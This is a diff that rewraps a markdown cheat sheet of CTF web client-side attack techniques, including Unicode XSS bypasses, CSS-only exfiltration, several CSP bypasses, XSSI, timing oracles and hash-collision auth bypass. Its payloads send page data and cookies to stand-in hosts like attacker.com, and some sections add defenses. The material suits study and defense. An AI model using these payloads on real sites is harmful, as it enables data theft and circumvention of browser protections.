@@ -1,34 +1,57 @@
 # CTF Web - Advanced Client-Side Attacks
 
-Unicode bypass, CSS-only exfiltration, behavioral JS frameworks, timing oracles, HMAC bypass, CSP bypasses, and XSSI techniques.
+Unicode bypass, CSS-only exfiltration, behavioral JS frameworks, timing oracles,
+HMAC bypass, CSP bypasses, and XSSI techniques.
 
 ## Table of Contents
 
-- [Unicode Case Folding XSS Bypass (UNbreakable 2026)](#unicode-case-folding-xss-bypass-unbreakable-2026)
-- [CSS Font Glyph Width + Container Query Exfiltration (UNbreakable 2026)](#css-font-glyph-width--container-query-exfiltration-unbreakable-2026)
-- [Hyperscript CDN CSP Bypass (UNbreakable 2026)](#hyperscript-cdn-csp-bypass-unbreakable-2026)
-- [PBKDF2 Prefix Timing Oracle via postMessage (UNbreakable 2026)](#pbkdf2-prefix-timing-oracle-via-postmessage-unbreakable-2026)
-- [Client-Side HMAC Bypass via Leaked JS Secret (Codegate 2013)](#client-side-hmac-bypass-via-leaked-js-secret-codegate-2013)
-- [Terminal Control Character Obfuscation (SECCON 2015)](#terminal-control-character-obfuscation-seccon-2015)
-- [CSP Bypass via Cloud Function Whitelisted Domain (BSidesSF 2025)](#csp-bypass-via-cloud-function-whitelisted-domain-bsidessf-2025)
-- [CSP Nonce Bypass via base Tag Hijacking (BSidesSF 2026)](#csp-nonce-bypass-via-base-tag-hijacking-bsidessf-2026)
-- [XSSI via JSONP Callback with Cloud Function Exfiltration (BSidesSF 2026)](#xssi-via-jsonp-callback-with-cloud-function-exfiltration-bsidessf-2026)
-- [CSP Bypass via link prefetch (Boston Key Party 2016)](#csp-bypass-via-link-prefetch-boston-key-party-2016)
-- [Cross-Origin XSS via Shared Parent Domain Cookie Injection (0CTF 2017)](#cross-origin-xss-via-shared-parent-domain-cookie-injection-0ctf-2017)
-- [Chrome Unicode URL Normalization Bypass (RCTF 2017)](#chrome-unicode-url-normalization-bypass-rctf-2017)
-- [XSS Dot-Filter Bypass via Decimal IP and Bracket Notation (33C3 CTF 2016)](#xss-dot-filter-bypass-via-decimal-ip-and-bracket-notation-33c3-ctf-2016)
-- [XSS via Referer Header Injection (Tokyo Westerns 2017)](#xss-via-referer-header-injection-tokyo-westerns-2017)
-- [Java hashCode() Collision for Auth Bypass (CSAW 2017)](#java-hashcode-collision-for-auth-bypass-csaw-2017)
-- [CSS @font-face unicode-range Data Exfiltration (Harekaze CTF 2018)](#css-font-face-unicode-range-data-exfiltration-harekaze-ctf-2018)
-- [postMessage Null Origin Bypass via data URI Iframe (BackdoorCTF 2018)](#postmessage-null-origin-bypass-via-data-uri-iframe-backdoorctf-2018)
-- [CSP Bypass via Attacker-Controlled Mime Type for Same-Origin Scripts (Midnight Sun CTF Finals 2018)](#csp-bypass-via-attacker-controlled-mime-type-for-same-origin-scripts-midnight-sun-ctf-finals-2018)
-- [React Component State Extraction via __reactInternalInstance$ (RCTF 2018)](#react-component-state-extraction-via-__reactinternalinstance-rctf-2018)
+- [Unicode Case Folding XSS Bypass (UNbreakable
+  2026)](#unicode-case-folding-xss-bypass-unbreakable-2026)
+- [CSS Font Glyph Width + Container Query Exfiltration (UNbreakable
+  2026)](#css-font-glyph-width--container-query-exfiltration-unbreakable-2026)
+- [Hyperscript CDN CSP Bypass (UNbreakable
+  2026)](#hyperscript-cdn-csp-bypass-unbreakable-2026)
+- [PBKDF2 Prefix Timing Oracle via postMessage (UNbreakable
+  2026)](#pbkdf2-prefix-timing-oracle-via-postmessage-unbreakable-2026)
+- [Client-Side HMAC Bypass via Leaked JS Secret (Codegate
+  2013)](#client-side-hmac-bypass-via-leaked-js-secret-codegate-2013)
+- [Terminal Control Character Obfuscation (SECCON
+  2015)](#terminal-control-character-obfuscation-seccon-2015)
+- [CSP Bypass via Cloud Function Whitelisted Domain (BSidesSF
+  2025)](#csp-bypass-via-cloud-function-whitelisted-domain-bsidessf-2025)
+- [CSP Nonce Bypass via base Tag Hijacking (BSidesSF
+  2026)](#csp-nonce-bypass-via-base-tag-hijacking-bsidessf-2026)
+- [XSSI via JSONP Callback with Cloud Function Exfiltration (BSidesSF
+  2026)](#xssi-via-jsonp-callback-with-cloud-function-exfiltration-bsidessf-2026)
+- [CSP Bypass via link prefetch (Boston Key Party
+  2016)](#csp-bypass-via-link-prefetch-boston-key-party-2016)
+- [Cross-Origin XSS via Shared Parent Domain Cookie Injection (0CTF
+  2017)](#cross-origin-xss-via-shared-parent-domain-cookie-injection-0ctf-2017)
+- [Chrome Unicode URL Normalization Bypass (RCTF
+  2017)](#chrome-unicode-url-normalization-bypass-rctf-2017)
+- [XSS Dot-Filter Bypass via Decimal IP and Bracket Notation (33C3 CTF
+  2016)](#xss-dot-filter-bypass-via-decimal-ip-and-bracket-notation-33c3-ctf-2016)
+- [XSS via Referer Header Injection (Tokyo Westerns
+  2017)](#xss-via-referer-header-injection-tokyo-westerns-2017)
+- [Java hashCode() Collision for Auth Bypass (CSAW
+  2017)](#java-hashcode-collision-for-auth-bypass-csaw-2017)
+- [CSS @font-face unicode-range Data Exfiltration (Harekaze CTF
+  2018)](#css-font-face-unicode-range-data-exfiltration-harekaze-ctf-2018)
+- [postMessage Null Origin Bypass via data URI Iframe (BackdoorCTF
+  2018)](#postmessage-null-origin-bypass-via-data-uri-iframe-backdoorctf-2018)
+- [CSP Bypass via Attacker-Controlled Mime Type for Same-Origin Scripts
+  (Midnight Sun CTF Finals
+  2018)](#csp-bypass-via-attacker-controlled-mime-type-for-same-origin-scripts-midnight-sun-ctf-finals-2018)
+- [React Component State Extraction via __reactInternalInstance$ (RCTF
+  2018)](#react-component-state-extraction-via-__reactinternalinstance-rctf-2018)
 
 ---
 
 ## Unicode Case Folding XSS Bypass (UNbreakable 2026)
 
-**Pattern (demolition):** Server-side sanitizer (Flask regex `<\s*/?\s*script`) only matches ASCII. A second processing layer (Go `strings.EqualFold`) applies Unicode case folding, which canonicalizes `ſ` (U+017F, Latin Long S) to `s`.
+**Pattern (demolition):** Server-side sanitizer (Flask regex `<\s*/?\s*script`)
+only matches ASCII. A second processing layer (Go `strings.EqualFold`) applies
+Unicode case folding, which canonicalizes `ſ` (U+017F, Latin Long S) to `s`.
 
 **Payload:**
 
@@ -38,8 +61,10 @@ Unicode bypass, CSS-only exfiltration, behavioral JS frameworks, timing oracles,
 
 **How it works:**
 
-1. Flask regex checks for `<script` -- `<ſcript` does not match (ſ ≠ s in ASCII regex)
-2. Go's `strings.EqualFold` canonicalizes `ſ` to `s`, treating `<ſcript>` as `<script>`
+1. Flask regex checks for `<script` -- `<ſcript` does not match (ſ ≠ s in ASCII
+   regex)
+2. Go's `strings.EqualFold` canonicalizes `ſ` to `s`, treating `<ſcript>` as
+   `<script>`
 3. Frontend inserts via `innerHTML` -- browser parses the now-valid script tag
 
 **Other Unicode folding pairs for bypass:**
@@ -49,34 +74,47 @@ Unicode bypass, CSS-only exfiltration, behavioral JS frameworks, timing oracles,
 - `ﬁ` (U+FB01) -> `fi`
 - `K` (U+212A, Kelvin sign) -> `k` / `K`
 
-**Key insight:** Different layers applying different normalization standards (ASCII-only regex vs. Unicode-aware case folding) create bypass opportunities. Check what processing each layer applies.
+**Key insight:** Different layers applying different normalization standards
+(ASCII-only regex vs. Unicode-aware case folding) create bypass opportunities.
+Check what processing each layer applies.
 
 ---
 
 ## CSS Font Glyph Width + Container Query Exfiltration (UNbreakable 2026)
 
-**Pattern (larpin):** Exfiltrate inline script content (e.g., `window.__USER_CONFIG__`) via CSS injection without JavaScript execution. Uses custom font glyph widths and CSS container queries as an oracle.
+**Pattern (larpin):** Exfiltrate inline script content (e.g.,
+`window.__USER_CONFIG__`) via CSS injection without JavaScript execution. Uses
+custom font glyph widths and CSS container queries as an oracle.
 
 **Technique:**
 
-1. **Target selection** -- CSS selector targets inline script: `script:not([src]):has(+script[src*='purify'])`
-2. **Custom font** -- Each character glyph has a unique advance width: `width = (char_index + 1) * 1536` font units
-3. **Container query oracle** -- Wrapping element uses `container-type: inline-size`. Container queries match specific width ranges to trigger background-image requests:
+1. **Target selection** -- CSS selector targets inline script:
+   `script:not([src]):has(+script[src*='purify'])`
+2. **Custom font** -- Each character glyph has a unique advance width: `width =
+   (char_index + 1) * 1536` font units
+3. **Container query oracle** -- Wrapping element uses `container-type:
+   inline-size`. Container queries match specific width ranges to trigger
+   background-image requests:
 
 ```css
 @container (min-width: 150px) and (max-width: 160px) {
   .probe { background: url('https://attacker.com/?char=a&pos=0'); }
 }
 ```
-1. **Per-character probing** -- Iterate positions, each probe narrows to one character based on measured width
+1. **Per-character probing** -- Iterate positions, each probe narrows to one
+   character based on measured width
 
-**Key insight:** CSS container queries (no JavaScript needed) combined with custom font metrics create a pixel-perfect oracle for text content. Works even under strict CSP that blocks all scripts.
+**Key insight:** CSS container queries (no JavaScript needed) combined with
+custom font metrics create a pixel-perfect oracle for text content. Works even
+under strict CSP that blocks all scripts.
 
 ---
 
 ## Hyperscript CDN CSP Bypass (UNbreakable 2026)
 
-**Pattern (minegamble):** CSP allows `cdnjs.cloudflare.com` scripts. Hyperscript (`_hyperscript`) processes `_=` attributes client-side after HTML sanitization, enabling post-sanitization code execution.
+**Pattern (minegamble):** CSP allows `cdnjs.cloudflare.com` scripts. Hyperscript
+(`_hyperscript`) processes `_=` attributes client-side after HTML sanitization,
+enabling post-sanitization code execution.
 
 **Payload:**
 
@@ -89,16 +127,23 @@ Unicode bypass, CSS-only exfiltration, behavioral JS frameworks, timing oracles,
 
 1. HTML passes sanitizer (no inline script, no event handlers)
 2. Hyperscript library loads from CDN (allowed by CSP)
-3. Hyperscript scans DOM for `_=` attributes and executes them as behavioral directives
-4. `on load` triggers arbitrary actions including fetch, DOM manipulation, cookie access
+3. Hyperscript scans DOM for `_=` attributes and executes them as behavioral
+   directives
+4. `on load` triggers arbitrary actions including fetch, DOM manipulation,
+   cookie access
 
-**Key insight:** Hyperscript, Alpine.js (`x-data`, `x-init`), htmx (`hx-get`, `hx-trigger`), and similar declarative JS frameworks execute code from HTML attributes that sanitizers don't recognize. If any CDN-hosted behavioral framework is CSP-allowed, it bypasses both CSP and HTML sanitizers.
+**Key insight:** Hyperscript, Alpine.js (`x-data`, `x-init`), htmx (`hx-get`,
+`hx-trigger`), and similar declarative JS frameworks execute code from HTML
+attributes that sanitizers don't recognize. If any CDN-hosted behavioral
+framework is CSP-allowed, it bypasses both CSP and HTML sanitizers.
 
 ---
 
 ## PBKDF2 Prefix Timing Oracle via postMessage (UNbreakable 2026)
 
-**Pattern (svfgp):** Server checks `secret.startsWith(candidate)` where verification involves expensive PBKDF2 (3M iterations). Mismatches return fast; matches run the full KDF, creating a measurable timing difference.
+**Pattern (svfgp):** Server checks `secret.startsWith(candidate)` where
+verification involves expensive PBKDF2 (3M iterations). Mismatches return fast;
+matches run the full KDF, creating a measurable timing difference.
 
 **Exfiltration via postMessage:**
 
@@ -121,19 +166,25 @@ async function probeChar(known, candidates) {
 }
 ```
 
-**Key insight:** Any expensive server-side operation (PBKDF2, bcrypt, Argon2) guarded by a short-circuit prefix check creates a timing oracle. The `startsWith` fast-fail vs. full-KDF timing difference is measurable cross-origin via popup navigation timing.
+**Key insight:** Any expensive server-side operation (PBKDF2, bcrypt, Argon2)
+guarded by a short-circuit prefix check creates a timing oracle. The
+`startsWith` fast-fail vs. full-KDF timing difference is measurable cross-origin
+via popup navigation timing.
 
 ---
 
 ## Client-Side HMAC Bypass via Leaked JS Secret (Codegate 2013)
 
-**Pattern:** Application builds request URLs client-side with an HMAC parameter. The secret key is hardcoded in obfuscated JavaScript.
+**Pattern:** Application builds request URLs client-side with an HMAC parameter.
+The secret key is hardcoded in obfuscated JavaScript.
 
 **Attack steps:**
 
-1. Deobfuscate client-side JS (jsbeautifier.org or browser DevTools pretty-print)
+1. Deobfuscate client-side JS (jsbeautifier.org or browser DevTools
+   pretty-print)
 2. Locate the signing function and extract the hardcoded secret
-3. Use the leaked function directly in browser console to forge valid signatures for arbitrary requests
+3. Use the leaked function directly in browser console to forge valid signatures
+   for arbitrary requests
 
 ```javascript
 // Discovered in deobfuscated main.js:
@@ -147,13 +198,18 @@ var forgedUrl = "/load?p=index.php&s=" + calcSHA1("index.php" + "Ace in the Hole
 // Fetching index.php via the p parameter returns raw PHP source code
 ```
 
-**Key insight:** Client-side HMAC/signature schemes leak the secret by definition -- the signing key must be present in the JavaScript. Deobfuscate the JS, extract the secret, then forge signatures for any parameter value. Check for global functions like `calcSHA1`, `hmac`, `sign` in the browser console.
+**Key insight:** Client-side HMAC/signature schemes leak the secret by
+definition -- the signing key must be present in the JavaScript. Deobfuscate the
+JS, extract the secret, then forge signatures for any parameter value. Check for
+global functions like `calcSHA1`, `hmac`, `sign` in the browser console.
 
 ---
 
 ## Terminal Control Character Obfuscation (SECCON 2015)
 
-Server responses may hide data using ASCII backspace (0x08) characters. The terminal renders `S\x08` as a space (overwrites 'S'), making the flag invisible in normal display. Extract by reading raw bytes:
+Server responses may hide data using ASCII backspace (0x08) characters. The
+terminal renders `S\x08` as a space (overwrites 'S'), making the flag invisible
+in normal display. Extract by reading raw bytes:
 
 ```python
 import socket
@@ -168,10 +224,12 @@ flag = data.replace(b'\x08', b'').replace(b' ', b'')
 
 ## CSP Bypass via Cloud Function Whitelisted Domain (BSidesSF 2025)
 
-When Content-Security-Policy whitelists cloud platform domains (e.g., `*.us-central1.run.app`, `*.cloudfunctions.net`, `*.azurewebsites.net`):
+When Content-Security-Policy whitelists cloud platform domains (e.g.,
+`*.us-central1.run.app`, `*.cloudfunctions.net`, `*.azurewebsites.net`):
 
 1. Deploy a malicious script to the whitelisted cloud platform
-2. Load it via `<script src="https://your-func-xxxxx.us-central1.run.app">` -- passes CSP
+2. Load it via `<script src="https://your-func-xxxxx.us-central1.run.app">` --
+   passes CSP
 3. Exfiltrate data from the vulnerable page
 
 ```python
@@ -189,15 +247,22 @@ def serveIt(request):
                        'Access-Control-Allow-Origin': '*'})
 ```
 
-Deploy with `gcloud functions deploy serveIt --runtime python39 --trigger-http --allow-unauthenticated`.
+Deploy with `gcloud functions deploy serveIt --runtime python39 --trigger-http
+--allow-unauthenticated`.
 
-**Key insight:** Cloud platform domains are shared infrastructure. Whitelisting `*.run.app` or `*.cloudfunctions.net` in CSP allows any attacker-deployed function to serve scripts. Prefer `nonce-based` or `hash-based` CSP over domain whitelists for cloud-hosted applications.
+**Key insight:** Cloud platform domains are shared infrastructure. Whitelisting
+`*.run.app` or `*.cloudfunctions.net` in CSP allows any attacker-deployed
+function to serve scripts. Prefer `nonce-based` or `hash-based` CSP over domain
+whitelists for cloud-hosted applications.
 
 ---
 
 ## CSP Nonce Bypass via base Tag Hijacking (BSidesSF 2026)
 
-**Pattern (web-tutorial-2):** CSP uses `script-src 'nonce-xxx'` to restrict script execution to nonced scripts. However, the CSP is missing the `base-uri` directive. If you can inject HTML before a nonced script that loads from a relative URL, inject a `<base>` tag to redirect the relative URL to your server.
+**Pattern (web-tutorial-2):** CSP uses `script-src 'nonce-xxx'` to restrict
+script execution to nonced scripts. However, the CSP is missing the `base-uri`
+directive. If you can inject HTML before a nonced script that loads from a
+relative URL, inject a `<base>` tag to redirect the relative URL to your server.
 
 **Vulnerable CSP:**
 
@@ -218,8 +283,10 @@ Notice: no `base-uri` directive.
 
 **How it works:**
 
-1. The `<base href="https://attacker.com/">` tag changes the base URL for all relative URLs on the page
-2. When the browser encounters `<script nonce="abc123" src="test.js">`, it resolves `test.js` relative to the new base -> `https://attacker.com/test.js`
+1. The `<base href="https://attacker.com/">` tag changes the base URL for all
+   relative URLs on the page
+2. When the browser encounters `<script nonce="abc123" src="test.js">`, it
+   resolves `test.js` relative to the new base -> `https://attacker.com/test.js`
 3. The script has a valid nonce, so CSP allows it
 4. The script loads from the attacker's server, executing arbitrary JavaScript
 
@@ -241,11 +308,20 @@ fetch('/api/flag')
 <base href="https://attacker.com/">
 ```
 
-**Key insight:** The `<base>` tag affects ALL relative URLs on the page, including nonced scripts. CSP `script-src 'nonce-xxx'` only validates that the nonce matches -- it does NOT restrict where the script is loaded from (that would require `script-src` with domain restrictions). Without `base-uri 'self'` or `base-uri 'none'` in the CSP, any HTML injection point before a relative-URL nonced script enables full CSP bypass.
+**Key insight:** The `<base>` tag affects ALL relative URLs on the page,
+including nonced scripts. CSP `script-src 'nonce-xxx'` only validates that the
+nonce matches -- it does NOT restrict where the script is loaded from (that
+would require `script-src` with domain restrictions). Without `base-uri 'self'`
+or `base-uri 'none'` in the CSP, any HTML injection point before a relative-URL
+nonced script enables full CSP bypass.
 
-**Defense:** Always include `base-uri 'self'` or `base-uri 'none'` in CSP policies that use nonces. This prevents `<base>` tag injection from redirecting script sources.
+**Defense:** Always include `base-uri 'self'` or `base-uri 'none'` in CSP
+policies that use nonces. This prevents `<base>` tag injection from redirecting
+script sources.
 
-**Detection:** Check CSP for `script-src 'nonce-...'` combined with missing `base-uri` directive. Look for nonced `<script src="relative.js">` tags (relative URL, not absolute) that appear after a potential injection point.
+**Detection:** Check CSP for `script-src 'nonce-...'` combined with missing
+`base-uri` directive. Look for nonced `<script src="relative.js">` tags
+(relative URL, not absolute) that appear after a potential injection point.
 
 **References:** BSidesSF 2026 "web-tutorial-2"
 
@@ -255,9 +331,15 @@ fetch('/api/flag')
 
 **Pattern (three-questions-3):** Multi-stage attack chain:
 
-1. **Cookie hash inversion:** User ID cookie is `SHA1(numeric_id)` where ID is a small integer (1-100000). Brute-force the hash to recover the numeric ID.
-2. **IDOR on debug endpoint:** `/debug/game-state?user_id=<numeric_id>` returns game state (discovered via HTML comments + robots.txt).
-3. **XSSI exfiltration:** The admin's game state is exfiltrated via Cross-Site Script Inclusion. A JSONP-like endpoint (`/characters.js?callback=leak`) wraps response data in a function call. Inject a `<script src>` tag via an admin message feature that loads this endpoint with a custom callback, which forwards the data to an attacker-controlled cloud function.
+1. **Cookie hash inversion:** User ID cookie is `SHA1(numeric_id)` where ID is a
+   small integer (1-100000). Brute-force the hash to recover the numeric ID.
+2. **IDOR on debug endpoint:** `/debug/game-state?user_id=<numeric_id>` returns
+   game state (discovered via HTML comments + robots.txt).
+3. **XSSI exfiltration:** The admin's game state is exfiltrated via Cross-Site
+   Script Inclusion. A JSONP-like endpoint (`/characters.js?callback=leak`)
+   wraps response data in a function call. Inject a `<script src>` tag via an
+   admin message feature that loads this endpoint with a custom callback, which
+   forwards the data to an attacker-controlled cloud function.
 
 ```html
 <!-- Injected via /admin-message endpoint -->
@@ -285,30 +367,50 @@ for i in range(1, 100001):
 # GET /debug/game-state?user_id={recovered_id}
 ```
 
-**Key insight:** XSSI (Cross-Site Script Inclusion) exploits endpoints that return JavaScript (JSONP callbacks, JS variable assignments) containing sensitive data. Unlike XSS, XSSI doesn't require injecting script into the target page -- it loads the target's script cross-origin. The `callback` parameter in JSONP endpoints is the classic vector. Combined with an admin bot that visits attacker-controlled pages, this enables server-side data exfiltration.
+**Key insight:** XSSI (Cross-Site Script Inclusion) exploits endpoints that
+return JavaScript (JSONP callbacks, JS variable assignments) containing
+sensitive data. Unlike XSS, XSSI doesn't require injecting script into the
+target page -- it loads the target's script cross-origin. The `callback`
+parameter in JSONP endpoints is the classic vector. Combined with an admin bot
+that visits attacker-controlled pages, this enables server-side data
+exfiltration.
 
-**When to recognize:** Application has JSONP endpoints or serves JavaScript files with dynamic data. CSP may allow `script-src` from same origin. Look for `?callback=` or `?jsonp=` parameters. The attack chain typically combines: weak cookie hashing -> IDOR -> XSSI -> OOB exfiltration.
+**When to recognize:** Application has JSONP endpoints or serves JavaScript
+files with dynamic data. CSP may allow `script-src` from same origin. Look for
+`?callback=` or `?jsonp=` parameters. The attack chain typically combines: weak
+cookie hashing -> IDOR -> XSSI -> OOB exfiltration.
 
-**Defense:** Disable JSONP/callback parameters. Return `Content-Type: application/json` (not `application/javascript`). Add `X-Content-Type-Options: nosniff`. Use CORS properly instead of JSONP.
+**Defense:** Disable JSONP/callback parameters. Return `Content-Type:
+application/json` (not `application/javascript`). Add `X-Content-Type-Options:
+nosniff`. Use CORS properly instead of JSONP.
 
 ---
 
 ## CSP Bypass via link prefetch (Boston Key Party 2016)
 
-`<link rel="prefetch">` is not blocked by CSP `script-src` directives, enabling scriptless data exfiltration:
+`<link rel="prefetch">` is not blocked by CSP `script-src` directives, enabling
+scriptless data exfiltration:
 
 ```html
 <link rel="prefetch" href="http://attacker.com/steal?data=SECRET">
 <meta http-equiv="refresh" content="0; url=http://attacker.com/steal">
 ```
 
-**Key insight:** CSP restricts script execution but not navigation or resource prefetch. Use `<link rel="prefetch">` or `<meta http-equiv="refresh">` for scriptless exfiltration when XSS is possible but `script-src` blocks inline/remote JS. Data is sent via URL parameters or the `Referer` header.
+**Key insight:** CSP restricts script execution but not navigation or resource
+prefetch. Use `<link rel="prefetch">` or `<meta http-equiv="refresh">` for
+scriptless exfiltration when XSS is possible but `script-src` blocks
+inline/remote JS. Data is sent via URL parameters or the `Referer` header.
 
 ---
 
 ## Cross-Origin XSS via Shared Parent Domain Cookie Injection (0CTF 2017)
 
-**Pattern (complicated xss):** When an attacker-accessible page and the XSS target share a second-level domain (e.g., `user.example.vip` and `admin.example.vip`), cookies set with `domain=.example.vip` are sent to both subdomains. Inject an XSS payload via a cookie value on the attacker-accessible page, then redirect the victim to the admin interface where the cookie renders as XSS.
+**Pattern (complicated xss):** When an attacker-accessible page and the XSS
+target share a second-level domain (e.g., `user.example.vip` and
+`admin.example.vip`), cookies set with `domain=.example.vip` are sent to both
+subdomains. Inject an XSS payload via a cookie value on the attacker-accessible
+page, then redirect the victim to the admin interface where the cookie renders
+as XSS.
 
 ```javascript
 // On attacker-accessible subdomain: set cookie for shared parent domain
@@ -324,13 +426,19 @@ window.XMLHttpRequest = iframe.contentWindow.XMLHttpRequest;
 // Now use restored XMLHttpRequest to exfiltrate admin data
 ```
 
-**Key insight:** Domain-scoped cookies cross subdomain boundaries. If any subdomain reflects cookie values without sanitization, setting a malicious cookie from a different subdomain achieves XSS on the target. The iframe trick restores `XMLHttpRequest` when the sandbox environment overrides it.
+**Key insight:** Domain-scoped cookies cross subdomain boundaries. If any
+subdomain reflects cookie values without sanitization, setting a malicious
+cookie from a different subdomain achieves XSS on the target. The iframe trick
+restores `XMLHttpRequest` when the sandbox environment overrides it.
 
 ---
 
 ## Chrome Unicode URL Normalization Bypass (RCTF 2017)
 
-**Pattern:** Chrome normalizes certain Unicode characters to ASCII equivalents during URL processing (IDNA/punycode normalization). This can bypass length restrictions or character filters imposed by the application on domain names or URL components.
+**Pattern:** Chrome normalizes certain Unicode characters to ASCII equivalents
+during URL processing (IDNA/punycode normalization). This can bypass length
+restrictions or character filters imposed by the application on domain names or
+URL components.
 
 **Fuzzing for Unicode-to-ASCII mappings:**
 
@@ -381,13 +489,23 @@ url = "http://e\uff58ample.com/payload"
 # Chrome normalizes to http://example.com/payload
 ```
 
-**Key insight:** Chrome's IDNA/punycode normalization converts certain Unicode characters to ASCII equivalents. A 6-character Unicode domain may resolve to an 8-character ASCII domain, bypassing length checks imposed by the application. Fullwidth Latin characters (U+FF00-U+FF5E) are particularly useful as they have 1:1 ASCII mappings. This applies to any client-side URL validation that doesn't apply the same normalization as the browser.
+**Key insight:** Chrome's IDNA/punycode normalization converts certain Unicode
+characters to ASCII equivalents. A 6-character Unicode domain may resolve to an
+8-character ASCII domain, bypassing length checks imposed by the application.
+Fullwidth Latin characters (U+FF00-U+FF5E) are particularly useful as they have
+1:1 ASCII mappings. This applies to any client-side URL validation that doesn't
+apply the same normalization as the browser.
 
 ---
 
 ## XSS Dot-Filter Bypass via Decimal IP and Bracket Notation (33C3 CTF 2016)
 
-**Pattern (yoso):** When an XSS filter strips dots from URLs (blocking `attacker.com` and `document.cookie`), bypass using: (1) Convert IP addresses to decimal format (`92.123.45.67` → single integer), eliminating all dots from the URL. (2) Use JavaScript bracket notation for property access: `window["location"]`, `document["cookie"]`. (3) Use `"str"["concat"]()` instead of the `+` operator for string concatenation.
+**Pattern (yoso):** When an XSS filter strips dots from URLs (blocking
+`attacker.com` and `document.cookie`), bypass using: (1) Convert IP addresses to
+decimal format (`92.123.45.67` → single integer), eliminating all dots from the
+URL. (2) Use JavaScript bracket notation for property access:
+`window["location"]`, `document["cookie"]`. (3) Use `"str"["concat"]()` instead
+of the `+` operator for string concatenation.
 
 ```html
 <!-- Filter blocks dots, breaking: document.cookie, attacker.com -->
@@ -401,13 +519,19 @@ url = "http://e\uff58ample.com/payload"
 <!-- http://1558071511/ resolves to 92.123.45.67 -->
 ```
 
-**Key insight:** Decimal IP addresses are valid in URLs and contain no dots. Combined with JavaScript's bracket notation (which uses string keys instead of dot access), this bypasses any filter that targets the dot character.
+**Key insight:** Decimal IP addresses are valid in URLs and contain no dots.
+Combined with JavaScript's bracket notation (which uses string keys instead of
+dot access), this bypasses any filter that targets the dot character.
 
 ---
 
 ## XSS via Referer Header Injection (Tokyo Westerns 2017)
 
-**Pattern:** The HTTP `Referer` header is reflected into a `<meta http-equiv="refresh">` tag (or other HTML context) without sanitization, enabling XSS. Combined with WebRTC ICE candidate leakage, this enables discovery of the server's internal IP for subsequent SSRF to localhost-restricted endpoints.
+**Pattern:** The HTTP `Referer` header is reflected into a `<meta
+http-equiv="refresh">` tag (or other HTML context) without sanitization,
+enabling XSS. Combined with WebRTC ICE candidate leakage, this enables discovery
+of the server's internal IP for subsequent SSRF to localhost-restricted
+endpoints.
 
 ```html
 <!-- Vulnerable page template — Referer header reflected verbatim: -->
@@ -456,13 +580,21 @@ curl -v -H "Referer: test_marker" http://target/page 2>&1 | grep "test_marker"
 # e.g., http://192.168.1.1/admin — accessible only from internal network
 ```
 
-**Key insight:** The `Referer` header is rarely sanitized because it's not considered "user input" in the traditional sense. When reflected into `<meta refresh>`, `<script>`, or URL attributes, it enables XSS. WebRTC `RTCPeerConnection` ICE candidates leak internal IPs without any user interaction or special permissions — useful for mapping internal networks after initial XSS.
+**Key insight:** The `Referer` header is rarely sanitized because it's not
+considered "user input" in the traditional sense. When reflected into `<meta
+refresh>`, `<script>`, or URL attributes, it enables XSS. WebRTC
+`RTCPeerConnection` ICE candidates leak internal IPs without any user
+interaction or special permissions — useful for mapping internal networks after
+initial XSS.
 
 ---
 
 ## Java hashCode() Collision for Auth Bypass (CSAW 2017)
 
-**Pattern:** Java's `String.hashCode()` uses a 31-based polynomial rolling hash with 32-bit integer overflow. The small keyspace and simple structure make finding collisions trivial. When an application uses `hashCode()` for password comparison or token validation, forge a colliding string.
+**Pattern:** Java's `String.hashCode()` uses a 31-based polynomial rolling hash
+with 32-bit integer overflow. The small keyspace and simple structure make
+finding collisions trivial. When an application uses `hashCode()` for password
+comparison or token validation, forge a colliding string.
 
 ```java
 // Java hashCode formula:
@@ -532,15 +664,25 @@ def find_collision(target_str):
     pass
 ```
 
-**Key insight:** Java `hashCode()` produces trivial collisions due to its simple polynomial structure and 32-bit overflow. Never use it for security-sensitive comparisons (passwords, tokens, signatures). The collision space is dense — for most hash values, many short colliding strings exist. Use `hashCode()` only for hash table bucket assignment, never for equality/authentication checks.
+**Key insight:** Java `hashCode()` produces trivial collisions due to its simple
+polynomial structure and 32-bit overflow. Never use it for security-sensitive
+comparisons (passwords, tokens, signatures). The collision space is dense — for
+most hash values, many short colliding strings exist. Use `hashCode()` only for
+hash table bucket assignment, never for equality/authentication checks.
 
-**Detection:** Java source using `password.hashCode() == storedHash`, token comparison via `token.hashCode()`, or any security check using `.hashCode()` instead of `equals()` with a secure hash (bcrypt, PBKDF2, etc.).
+**Detection:** Java source using `password.hashCode() == storedHash`, token
+comparison via `token.hashCode()`, or any security check using `.hashCode()`
+instead of `equals()` with a secure hash (bcrypt, PBKDF2, etc.).
 
 ---
 
 ## CSS @font-face unicode-range Data Exfiltration (Harekaze CTF 2018)
 
-**Pattern:** Define a custom `@font-face` per character with a `unicode-range` that matches exactly one code point. When a headless browser (or admin bot) renders an element containing the target text, the browser fetches a different font URL for each character actually present. The attacker's server logs reveal which characters exist in the target element.
+**Pattern:** Define a custom `@font-face` per character with a `unicode-range`
+that matches exactly one code point. When a headless browser (or admin bot)
+renders an element containing the target text, the browser fetches a different
+font URL for each character actually present. The attacker's server logs reveal
+which characters exist in the target element.
 
 ```css
 /* Each @font-face triggers a fetch only if that character exists in .target */
@@ -610,13 +752,23 @@ app.run(host='0.0.0.0', port=80)
 # 3. Chain with :nth-child selectors if target chars are in separate elements
 ```
 
-**Key insight:** CSS `@font-face` with `unicode-range` triggers font fetches only for characters actually present in the target element. Works under strict CSP that blocks scripts but allows `style-src`. Cross-origin CSS must include `Content-Type: text/css`. Leaks character set (not order), so combine with positional CSS tricks if ordering matters. See also the [CSS Font Glyph Width + Container Query Exfiltration](#css-font-glyph-width--container-query-exfiltration-unbreakable-2026) technique for a more precise CSS-only oracle.
+**Key insight:** CSS `@font-face` with `unicode-range` triggers font fetches
+only for characters actually present in the target element. Works under strict
+CSP that blocks scripts but allows `style-src`. Cross-origin CSS must include
+`Content-Type: text/css`. Leaks character set (not order), so combine with
+positional CSS tricks if ordering matters. See also the [CSS Font Glyph Width +
+Container Query
+Exfiltration](#css-font-glyph-width--container-query-exfiltration-unbreakable-2026)
+technique for a more precise CSS-only oracle.
 
 ---
 
 ### postMessage Null Origin Bypass via data URI Iframe (BackdoorCTF 2018)
 
-**Pattern:** When a web application validates `postMessage` origins, a `data:` URI iframe has a `null` origin that bypasses same-origin checks. Many postMessage handlers check `event.origin !== expected` but don't account for `null` origins, allowing injection from a sandboxed context.
+**Pattern:** When a web application validates `postMessage` origins, a `data:`
+URI iframe has a `null` origin that bypasses same-origin checks. Many
+postMessage handlers check `event.origin !== expected` but don't account for
+`null` origins, allowing injection from a sandboxed context.
 
